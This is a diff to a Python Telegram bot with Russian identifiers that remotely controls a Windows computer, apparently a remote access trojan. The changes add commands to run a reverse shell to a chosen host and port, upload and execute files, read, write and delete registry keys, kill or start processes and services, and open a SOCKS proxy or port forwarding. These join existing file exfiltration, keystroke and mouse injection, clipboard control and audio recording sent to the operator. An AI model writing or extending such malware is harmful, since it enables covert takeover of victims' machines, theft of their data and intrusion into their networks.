     if ожидание == "rm":
-        tg_отправить(удалить_файл(текст), кб_файлы())
+        tg_отправить(удалить_файл(текст), rkb_файлы())
         return
     if ожидание == "mkdir":
-        tg_отправить(создать_папку(текст), кб_файлы())
+        tg_отправить(создать_папку(текст), rkb_файлы())
         return
     if ожидание == "search":
-        tg_отправить(f"<pre>{html.escape(поиск_файлов(текст))}</pre>", кб_файлы())
+        tg_отправить(f"<pre>{html.escape(поиск_файлов(текст))}</pre>", rkb_файлы())
         return
     if ожидание == "download":
         данные = скачать_файл(текст)
         if данные:
-            tg_отправить_документ(данные, os.path.basename(текст), f"⬇️ {html.escape(текст)}", кб_файлы())
+            tg_отправить_документ(данные, os.path.basename(текст), f"⬇️ {html.escape(текст)}", rkb_файлы())
         else:
-            tg_отправить(f"❌ Не смог скачать {html.escape(текст)}", кб_файлы())
+            tg_отправить(f"❌ Не смог скачать {html.escape(текст)}", rkb_файлы())
         return
     if ожидание == "upload_path":
         СОСТОЯНИЕ["путь_загрузки"] = текст
         СОСТОЯНИЕ["ожидание"] = "upload_file"
-        tg_отправить("⬆️ Теперь отправь файл (документ):", кб_назад())
+        tg_отправить("⬆️ Теперь отправь файл (документ):", rkb_файлы())
         return
     if ожидание == "upload_file":
         СОСТОЯНИЕ["ожидание"] = "upload_file"
-        tg_отправить("⬆️ Жду файл (документ), не текст.", кб_назад())
+        tg_отправить("⬆️ Жду файл (документ), не текст.", rkb_файлы())
+        return
+    if ожидание == "upload_run":
+        СОСТОЯНИЕ["ожидание"] = "upload_run"
+        tg_отправить("📥 Жду файл (документ), не текст.", rkb_файлы())
+        return
+    if ожидание == "play_audio":
+        СОСТОЯНИЕ["ожидание"] = "play_audio"
+        tg_отправить("🎵 Жду аудиофайл (документ), не текст.", rkb_эффекты())
         return
     if ожидание == "kb_type":
-        tg_отправить(ввести_текст(текст), кб_управление())
+        tg_отправить(ввести_текст(текст), rkb_управление())
         return
     if ожидание == "mouse_move":
         try:
             x, y = текст.split(",")
-            tg_отправить(двигать_мышь(x.strip(), y.strip()), кб_управление())
+            tg_отправить(двигать_мышь(x.strip(), y.strip()), rkb_управление())
         except Exception:
-            tg_отправить("❌ Формат: x,y", кб_управление())
+            tg_отправить("❌ Формат: x,y", rkb_управление())
         return
     if ожидание == "msg":
-        tg_отправить(показать_окно(текст), кб_эффекты())
+        tg_отправить(показать_окно(текст), rkb_эффекты())
         return
     if ожидание == "wallpaper":
-        tg_отправить(сменить_обои(текст), кб_эффекты())
+        tg_отправить(сменить_обои(текст), rkb_эффекты())
         return
     if ожидание == "open_url":
-        tg_отправить(открыть_url(текст), кб_эффекты())
+        tg_отправить(открыть_url(текст), rkb_эффекты())
         return
     if ожидание == "volume":
-        tg_отправить(громкость(текст if текст.strip() else None), кб_эффекты())
+        tg_отправить(громкость(текст if текст.strip() else None), rkb_эффекты())
         return
     if ожидание == "brightness":
-        tg_отправить(яркость(текст if текст.strip() else None), кб_эффекты())
+        tg_отправить(яркость(текст if текст.strip() else None), rkb_эффекты())
         return
     if ожидание == "speak":
-        tg_отправить(сказать(текст), кб_эффекты())
+        tg_отправить(сказать(текст), rkb_эффекты())
         return
     if ожидание == "audio_custom":
         try:
@@ -1383,12 +2142,70 @@ def обработать_текст(текст):
             if 1 <= сек <= 120:
                 _записать_и_отправить(сек)
             else:
-                tg_отправить("❌ 1-120", кб_звук())
+                tg_отправить("❌ 1-120", rkb_звук())
         except Exception:
-            tg_отправить("❌ Число", кб_звук())
+            tg_отправить("❌ Число", rkb_звук())
         return
     if ожидание == "clipboard_set":
-        tg_отправить(установить_буфер(текст), кб_буфер())
+        tg_отправить(установить_буфер(текст), rkb_буфер())
+        return
+    if ожидание == "registry_read":
+        tg_отправить(f"<pre>{html.escape(реестр_чтение(текст))}</pre>", rkb_система())
+        return
+    if ожидание == "registry_write":
+        части = текст.split("|")
+        if len(части) < 3:
+            tg_отправить("❌ Формат: путь|имя|значение", rkb_система())
+            return
+        tg_отправить(реестр_запись(части[0].strip(), части[1].strip(), части[2].strip()), rkb_система())
+        return
+    if ожидание == "registry_delete":
+        части = текст.split("|")
+        if len(части) < 2:
+            tg_отправить("❌ Формат: путь|имя", rkb_система())
+            return
+        tg_отправить(реестр_удаление(части[0].strip(), части[1].strip()), rkb_система())
+        return
+    if ожидание == "process_kill":
+        tg_отправить(убить_процесс(текст), rkb_система())
+        return
+    if ожидание == "process_start":
+        tg_отправить(запустить_процесс(текст), rkb_система())
+        return
+    if ожидание == "service_start":
+        tg_отправить(служба_старт(текст), rkb_система())
+        return
+    if ожидание == "service_stop":
+        tg_отправить(служба_стоп(текст), rkb_система())
+        return
+    if ожидание == "ping":
+        tg_отправить(f"<pre>{html.escape(пинг(текст))}</pre>", rkb_сеть())
+        return
+    if ожидание == "dns":
+        tg_отправить(f"<pre>{html.escape(dns_lookup(текст))}</pre>", rkb_сеть())
+        return
+    if ожидание == "traceroute":
+        tg_отправить(f"<pre>{html.escape(traceroute(текст))}</pre>", rkb_сеть())
+        return
+    if ожидание == "reverse_shell":
+        try:
+            хост, порт = текст.rsplit(":", 1)
+            tg_отправить(reverse_shell(хост.strip(), int(порт.strip())), rkb_сеть())
+        except Exception:
+            tg_отправить("❌ Формат: хост:порт", rkb_сеть())
+        return
+    if ожидание == "socks":
+        try:
+            tg_отправить(socks_start(int(текст.strip())), rkb_сеть())
+        except Exception:
+            tg_отправить("❌ Введи порт числом", rkb_сеть())
+        return
+    if ожидание == "port_forward":
+        части = текст.split("|")
+        if len(части) < 2:
+            tg_отправить("❌ Формат: локальный_порт|хост:порт", rkb_сеть())
+            return
+        tg_отправить(port_forward_start(части[0].strip(), части[1].strip()), rkb_сеть())
         return
 
     tg_отправить("❔ Не понял. /start — меню", rkb_главная())
@@ -1397,26 +2214,42 @@ def обработать_текст(текст):
 # ЗАГРУЗКА ФАЙЛА
 # ============================================================
 def обработать_документ(doc):
-    if СОСТОЯНИЕ.get("ожидание") != "upload_file":
+    ожидание = СОСТОЯНИЕ.get("ожидание")
+    if ожидание not in ("upload_file", "upload_run", "play_audio"):
         tg_отправить("❔ Сейчас не жду файл. Нажми «Загрузить» и укажи путь.", rkb_главная())
         return
     file_id = doc.get("file_id")
     r = _tg_вызов("getFile", {"file_id": file_id})
     if not r.get("ok"):
-        tg_отправить("❌ Не удалось получить файл", кб_файлы())
+        tg_отправить("❌ Не удалось получить файл", rkb_главная())
         return
     file_path = r["result"]["file_path"]
     url = f"https://api.telegram.org/file/bot{ТОКЕН}/{file_path}"
     try:
         данные = urllib.request.urlopen(url, timeout=60, context=_SSL_CTX).read()
     except Exception as e:
-        tg_отправить(f"❌ Ошибка скачивания: {html.escape(str(e))}", кб_файлы())
+        tg_отправить(f"❌ Ошибка скачивания: {html.escape(str(e))}", rkb_главная())
         return
+
+    имя = doc.get("file_name") or f"file_{int(time.time())}.bin"
+
+    if ожидание == "play_audio":
+        res = проиграть_аудио(данные, имя)
+        СОСТОЯНИЕ["ожидание"] = None
+        tg_отправить(f"<pre>{html.escape(res)}</pre>", rkb_эффекты())
+        return
+
+    if ожидание == "upload_run":
+        res = загрузить_и_запустить(данные, имя)
+        СОСТОЯНИЕ["ожидание"] = None
+        tg_отправить(f"<pre>{html.escape(res)}</pre>", rkb_файлы())
+        return
+
     цель = СОСТОЯНИЕ.get("путь_загрузки") or "C:\\Users\\Public\\uploaded.bin"
     res = загрузить_файл(цель, данные)
     СОСТОЯНИЕ["путь_загрузки"] = None
     СОСТОЯНИЕ["ожидание"] = None
-    tg_отправить(f"⬆️ {html.escape(res)} → {html.escape(цель)}", кб_файлы())
+    tg_отправить(f"⬆️ {html.escape(res)} → {html.escape(цель)}", rkb_файлы())
 
 # ============================================================
 # ОПРОС TELEGRAM
@@ -1455,9 +2288,9 @@ def цикл_опроса():
                 _сохранить_offset(offset)
                 if "callback_query" in upd:
                     try:
-                        обработать_кнопку(upd["callback_query"])
-                    except Exception as e:
-                        print("[!] кнопка:", e)
+                        tg_ответ_на_кнопку(upd["callback_query"].get("id"))
+                    except Exception:
+                        pass
                 elif "message" in upd:
                     msg = upd["message"]
                     if "document" in msg:
@@ -1465,6 +2298,35 @@ def цикл_опроса():
                             обработать_документ(msg["document"])
                         except Exception as e:
                             print("[!] документ:", e)
+                        continue
+                    if "audio" in msg:
+                        a = msg["audio"]
+                        mime = a.get("mime_type", "")
+                        if "mpeg" in mime or "mp3" in mime:
+                            расширение = ".mp3"
+                        elif "ogg" in mime or "opus" in mime:
+                            расширение = ".ogg"
+                        elif "wav" in mime:
+                            расширение = ".wav"
+                        elif "flac" in mime:
+                            расширение = ".flac"
+                        elif "mp4" in mime or "m4a" in mime:
+                            расширение = ".m4a"
+                        else:
+                            расширение = ".bin"
+                        a["file_name"] = a.get("file_name") or f"audio_{int(time.time())}{расширение}"
+                        try:
+                            обработать_документ(a)
+                        except Exception as e:
+                            print("[!] аудио:", e)
+                        continue
+                    if "voice" in msg:
+                        v = msg["voice"]
+                        v["file_name"] = v.get("file_name") or f"voice_{int(time.time())}.ogg"
+                        try:
+                            обработать_документ(v)
+                        except Exception as e:
+                            print("[!] голосовое:", e)
                         continue
                     текст = msg.get("text", "")
                     if текст == "/start":
